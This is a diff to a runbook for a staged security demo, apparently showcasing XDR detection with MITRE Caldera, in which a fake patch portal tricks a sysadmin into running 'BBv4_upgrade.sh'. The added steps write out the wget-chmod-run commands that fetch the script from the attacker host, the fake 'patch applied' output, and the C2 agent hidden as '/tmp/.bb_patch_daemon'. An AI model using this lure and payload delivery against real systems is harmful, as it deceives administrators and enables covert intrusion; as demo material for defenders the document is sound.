@@ -512,33 +512,58 @@ EOF
 python3 -m http.server 8080
 ```
 
-**3. Direct the sysadmin to the portal**
+**3. The sysadmin executes the patch — demo moment**
+
+> **Execution note:** `BBv4_upgrade.sh` runs on the **Ubuntu host** (outside Docker). The sandcat agent (Hermes) runs as a host process. All Caldera HTTP abilities still hit the right endpoints because Docker port-forwards 8888/9999/7777 to the host. XDR on the host sees everything directly.
 
 The presenter narrates: *"The sysadmin received an urgent message from IT Security with a link to the patch portal."*
 
-Sysadmin opens a browser and navigates to:
+**Show the portal** — open a browser to:
 ```
 http://<CALDERA_IP>:8080
 ```
 
-They see the Ergis Financial IT Security advisory, click **Download Patch**, and run:
+**Switch to the Broken Bank server** — sysadmin SSHs in:
 ```bash
+ssh user@<BROKEN_BANK_IP>
+```
+
+**Three commands. That's the attack.**
+```bash
+wget http://<CALDERA_IP>:8080/BBv4_upgrade.sh
 chmod +x BBv4_upgrade.sh
 ./BBv4_upgrade.sh
 ```
 
-The terminal prints the patching progress. `BBv4_upgrade.sh` downloads the sandcat agent from `http://<CALDERA_IP>:8888/file/download`, launches it as `/tmp/.bb_patch_daemon` in the background (group: `hermes`, 3s check-in), then exits cleanly.
+Terminal output the sysadmin sees:
+```
+╔═══════════════════════════════════════════════════╗
+║   Ergis Financial — Platform Security Patch       ║
+║   BBv4_upgrade — CVE-2025-55182 Remediation       ║
+╚═══════════════════════════════════════════════════╝
+
+[*] Checking platform version...
+[*] Downloading patch components from Ergis security server...
+[*] Applying security patch components...
+[*] Restarting affected platform services...
+
+[+] Patch applied successfully.
+[+] CVE-2025-55182 remediation complete.
+[+] Reference: ERGIS-SEC-2026-0047
+[+] Platform restart will complete within 60 seconds.
+```
+
+Hermes is now running silently in the background as `/tmp/.bb_patch_daemon`.
 
 ---
 
 ## Step 8 — Confirm Hermes Checks In to Caldera
 
-1. Watch the Caldera dashboard at `http://10.2.0.47:8888`
-2. When the sysadmin executes the "patch," Hermes phones home
-3. Confirm the agent appears in **Agents** with the name **Hermes** and host `10.3.0.51`
-4. At this point: **the demo is live**
+1. Watch the Caldera dashboard at `http://<CALDERA_IP>:8888`
+2. Within seconds, Hermes appears under **Agents** in group **hermes**, host `<BROKEN_BANK_IP>`
+3. At this point: **the demo is live**
 
-> **Narrative moment for the presenter:** *"The sysadmin just installed what they thought was a security patch. What they actually installed was Hermes. And Hermes just checked in. We're inside Ergis."*
+> **Presenter beat:** *"The sysadmin just installed what they thought was a security patch. What they actually installed was Hermes. And Hermes just checked in. We're inside Ergis."*
 
 ---
 
